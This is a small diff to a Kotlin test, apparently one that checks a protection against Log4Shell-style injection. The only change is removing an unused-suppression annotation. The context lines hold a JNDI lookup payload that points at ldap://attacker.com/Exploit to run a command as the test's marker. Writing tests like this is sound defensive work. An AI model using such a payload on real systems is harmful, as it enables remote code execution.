@@ -50,7 +50,6 @@ class ProtectionDemonstrationTest {
             .runIsolatedMethod(javaClass.name, "protectedShellBody")
     }
 
-    @Suppress("unused")
     fun protectedShellBody() {
         DemoFixture.create("protected-shell").use { fixture ->
             val payload = "\${jndi:ldap://attacker.com/Exploit?cmd=touch,${fixture.marker.absolutePath}}"
